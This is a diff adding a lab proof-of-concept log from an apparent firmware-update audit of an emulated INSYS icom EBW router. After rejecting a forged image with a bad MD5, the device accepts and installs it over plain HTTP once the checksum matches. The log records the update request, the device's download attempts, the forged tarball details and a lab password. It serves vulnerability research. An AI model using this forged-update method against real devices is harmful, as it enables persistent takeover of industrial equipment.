@@ -1,0 +1,121 @@
+
+===== 2026-12-29 07:14:14 A. device up; start streaming the device's own auto-update log to the lab UART
+
+[guest shell]# touch /var/log/auto_update; (tail -f /var/log/auto_update > /dev/ttyAMA1 2>&1 &); echo STREAM_ON
+STREAM_ON
+STREAM_ON
+STREAM_ON
+
+===== 2026-12-29 07:16:25 B. control run - fake update server (plain HTTP, 192.168.1.2:8000) ships a WRONG .md5
+{'ok': True, 'forged': '/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/INSYS_icom/EBW__B06-07/_work/lab/system_EBW_2.12.22_forged', 'image_id': '99', 'bad_md5': True}
+
+[host -> device] {"op": "http", "method": "POST", "path": "/cgi_c_update", "auth": true, "headers": {"Content-Type": "multipart/form-data; boundary=----B0607pocboundary"}, "body": null, "body_file": "autoupdate_body.bin"}
+[device -> host] HTTP 200 OK  (4541 bytes)
+HTTP response body (main pane, raw HTML):
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN" "http://www.w3.org/TR/html4/loose.dtd">
+
+<html><head><title>EBW </title>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8"><meta http-equiv="expires" content="0">
+<meta http-equiv="cache-control" content="no-cache">
+<meta http-equiv="pragma" content="no-cache">
+<link rel="stylesheet" type="text/css" href="./style7.css">
+<link rel="icon" type="image/png" href="./favicon.png"></head><body>
+<div class="sheet"><div class="head">
+<img src="/icons/top_bar.jpg" alt=""><div id="button_home"><a href="index.cgi" target="_par
+
+[guest shell]# cat /var/log/auto_update
+Mon Dec 28 23:16:25 CET 2026 | Started auto update
+Mon Dec 28 23:16:29 CET 2026 | Downloaded 46.system.tar.gz
+Mon Dec 28 23:16:29 CET 2026 | Update failed, MD5 checksum wrong
+Mon Dec 28 23:16:30 CET 2026 | Downloaded 46.system.tar.gz
+Mon Dec 28 23:16:31 CET 2026 | Update failed, MD5 checksum wrong
+Mon Dec 28 23:16:32 CET 2026 | Downloaded 46.system.tar.gz
+Mon Dec 28 23:16:33 CET 2026 | Update failed, MD5 checksum wrong
+Mon Dec 28 23:16:45 CET 2026 | Finished auto update
+Mon Dec 28 23:16:25 CET 2026 | Started auto update
+Mon Dec 28 23:16:29 CET 2026 | Downloaded 46.system.tar.gz
+Mon Dec 28 23:16:29 CET 2026 | Update failed, MD5 checksum wrong
+Mon Dec 28 23:16:30 CET 2026 | Downloaded 46.system.tar.gz
+Mon Dec 28 23:16:31 CET 2026 | Update failed, MD5 checksum wrong
+Mon Dec 28 23:16:32 CET 2026 | Downloaded 46.system.tar.gz
+Mon Dec 28 23:16:33 CET 2026 | Update failed, MD5 checksum wrong
+Mon Dec 28 23:16:45 CET 2026 | Finished auto update
+[check] device rejects the tarball only because of the MD5 mismatch: True; no reboot: True
+
+===== 2026-12-29 07:17:22 C. attack run - fake update server ships the forged system image with a MATCHING .md5 (both from the same tarball, same plain-HTTP channel)
+{'ok': True, 'forged': '/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/INSYS_icom/EBW__B06-07/_work/lab/system_EBW_2.12.22_forged', 'image_id': '99', 'bad_md5': False}
+
+[host -> device] {"op": "http", "method": "POST", "path": "/cgi_c_update", "auth": true, "headers": {"Content-Type": "multipart/form-data; boundary=----B0607pocboundary"}, "body": null, "body_file": "autoupdate_body.bin"}
+[device -> host] HTTP 200 OK  (4541 bytes)
+HTTP response body (main pane, raw HTML):
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN" "http://www.w3.org/TR/html4/loose.dtd">
+
+<html><head><title>EBW </title>
+<meta http-equiv="content-type" content="text/html; charset=UTF-8"><meta http-equiv="expires" content="0">
+<meta http-equiv="cache-control" content="no-cache">
+<meta http-equiv="pragma" content="no-cache">
+<link rel="stylesheet" type="text/css" href="./style7.css">
+<link rel="icon" type="image/png" href="./favicon.png"></head><body>
+<div class="sheet"><div class="head">
+<img src="/icons/top_bar.jpg" alt=""><div id="button_home"><a href="index.cgi" target="_par
+[check] the device rebooted by itself after the update (07:17:43); kernel boots seen in console.log: 2
+
+===== 2026-12-29 07:17:53 D. fake update server request log
+07:14:12 lab start; forged=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/INSYS_icom/EBW__B06-07/_work/lab/system_EBW_2.12.22_forged image_id=99
+07:14:12 lab web password for user insys: labpass (htpasswd_changed: insys:4aVoS990iF9vg)
+07:14:12 qemu pid 3513314 started 07:14:12
+07:14:20 probe 1: GET / -> 401 Unauthorized 267 bytes
+07:16:25 set: forged=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/INSYS_icom/EBW__B06-07/_work/lab/system_EBW_2.12.22_forged image_id=99 bad_md5=True
+07:16:25 probe 2: POST /cgi_c_update -> 200 OK 4541 bytes
+07:16:25 127.0.0.1:44768 GET /ebw/B0607LAB/12.data.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:25     -> 404 (lab server only offers: system)
+07:16:26 127.0.0.1:44772 GET /ebw/525400060701/12.data.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:26     -> 404 (lab server only offers: system)
+07:16:27 127.0.0.1:44786 GET /ebw/12.data.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:27     -> 404 (lab server only offers: system)
+07:16:28 127.0.0.1:44790 GET /ebw/B0607LAB/46.system.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:28     -> 200: forged tarball, members ['system', 'system.md5', '46.system', '46.system.md5'] (image 3296269 bytes, md5 00000000000000000000000000000000); tar.gz 6590013 bytes
+07:16:28     -> 200 6590013 bytes
+07:16:30 127.0.0.1:44800 GET /ebw/525400060701/46.system.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:30     -> 200: forged tarball, members ['system', 'system.md5', '46.system', '46.system.md5'] (image 3296269 bytes, md5 00000000000000000000000000000000); tar.gz 6590013 bytes
+07:16:30     -> 200 6590013 bytes
+07:16:31 127.0.0.1:44804 GET /ebw/46.system.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:31     -> 200: forged tarball, members ['system', 'system.md5', '46.system', '46.system.md5'] (image 3296269 bytes, md5 00000000000000000000000000000000); tar.gz 6590013 bytes
+07:16:32     -> 200 6590013 bytes
+07:16:33 127.0.0.1:44818 GET /ebw/B0607LAB/1.config.bin.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:33     -> 404 (lab server only offers: system)
+07:16:34 127.0.0.1:51744 GET /ebw/525400060701/1.config.bin.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:34     -> 404 (lab server only offers: system)
+07:16:35 127.0.0.1:51756 GET /ebw/1.config.bin.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:35     -> 404 (lab server only offers: system)
+07:16:36 127.0.0.1:51768 GET /ebw/B0607LAB/config.txt.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:36     -> 404 (lab server only offers: system)
+07:16:37 127.0.0.1:51778 GET /ebw/525400060701/config.txt.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:37     -> 404 (lab server only offers: system)
+07:16:38 127.0.0.1:51780 GET /ebw/config.txt.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:38     -> 404 (lab server only offers: system)
+07:16:39 127.0.0.1:51796 GET /ebw/B0607LAB/1.extapp.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:39     -> 404 (lab server only offers: system)
+07:16:40 127.0.0.1:51802 GET /ebw/525400060701/1.extapp.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:40     -> 404 (lab server only offers: system)
+07:16:41 127.0.0.1:51812 GET /ebw/1.extapp.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:41     -> 404 (lab server only offers: system)
+07:16:42 127.0.0.1:51826 GET /ebw/B0607LAB/1.sandbox.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:42     -> 404 (lab server only offers: system)
+07:16:43 127.0.0.1:51828 GET /ebw/525400060701/1.sandbox.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:43     -> 404 (lab server only offers: system)
+07:16:44 127.0.0.1:56102 GET /ebw/1.sandbox.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:16:44     -> 404 (lab server only offers: system)
+07:17:22 set: forged=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/INSYS_icom/EBW__B06-07/_work/lab/system_EBW_2.12.22_forged image_id=99 bad_md5=False
+07:17:22 127.0.0.1:53994 GET /ebw/B0607LAB/12.data.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:17:22     -> 404 (lab server only offers: system)
+07:17:23 probe 3: POST /cgi_c_update -> 200 OK 4541 bytes
+07:17:23 127.0.0.1:36868 GET /ebw/525400060701/12.data.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:17:23     -> 404 (lab server only offers: system)
+07:17:24 127.0.0.1:36874 GET /ebw/12.data.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:17:24     -> 404 (lab server only offers: system)
+07:17:26 127.0.0.1:36880 GET /ebw/B0607LAB/46.system.tar.gz Host=192.168.1.2:8000 UA=Wget Auth=
+07:17:26     -> 200: forged tarball, members ['system', 'system.md5', '46.system', '46.system.md5'] (image 3296269 bytes, md5 155e9b5c3b87784330b3db6581111876); tar.gz 6590054 bytes
+07:17:26     -> 200 6590054 bytes
+
+===== done
